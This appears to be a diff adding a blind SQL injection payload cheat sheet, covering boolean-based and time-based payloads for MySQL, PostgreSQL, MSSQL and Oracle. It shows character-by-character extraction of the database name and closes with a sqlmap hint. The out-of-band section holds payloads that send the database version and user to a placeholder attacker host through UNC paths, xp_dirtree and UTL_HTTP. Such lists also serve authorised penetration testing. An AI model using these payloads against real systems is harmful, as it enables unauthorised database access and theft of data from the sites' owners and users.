@@ -1,0 +1,35 @@
+# SQL injection — blind (boolean & time based). No visible data output.
+
+## --- Boolean-based: TRUE vs FALSE give different responses ---
+' AND '1'='1          # TRUE  (page normal)
+' AND '1'='2          # FALSE (page differs)
+' AND 1=1-- -
+' AND 1=2-- -
+# Extract char-by-char (example: first char of db name):
+' AND substring((SELECT database()),1,1)='a'-- -
+' AND ascii(substring((SELECT database()),1,1))>100-- -
+
+## --- Time-based: inject a delay; response lag = TRUE ---
+# MySQL
+' OR SLEEP(5)-- -
+' AND SLEEP(5)-- -
+' AND IF(1=1,SLEEP(5),0)-- -
+' AND IF(ascii(substring((SELECT database()),1,1))>100,SLEEP(5),0)-- -
+# PostgreSQL
+' OR pg_sleep(5)-- -
+' AND (SELECT 1 FROM pg_sleep(5))-- -
+# MSSQL
+'; WAITFOR DELAY '0:0:5'-- -
+' IF(1=1) WAITFOR DELAY '0:0:5'-- -
+# Oracle
+' AND 1=dbms_pipe.receive_message('a',5)-- -
+
+## --- Out-of-band (fastest blind extraction, needs OOB server) ---
+# MySQL (LOAD_FILE/UNC - Windows):
+' AND LOAD_FILE(concat('\\\\',(SELECT version()),'.YOUR-OOB\\x'))-- -
+# MSSQL:
+'; exec master..xp_dirtree '\\YOUR-OOB\x'-- -
+# Oracle:
+' AND (SELECT UTL_HTTP.request('http://YOUR-OOB/'||(SELECT user FROM dual)) FROM dual) IS NOT NULL-- -
+
+# Automate char-by-char extraction with sqlmap --technique=BT (boolean+time).
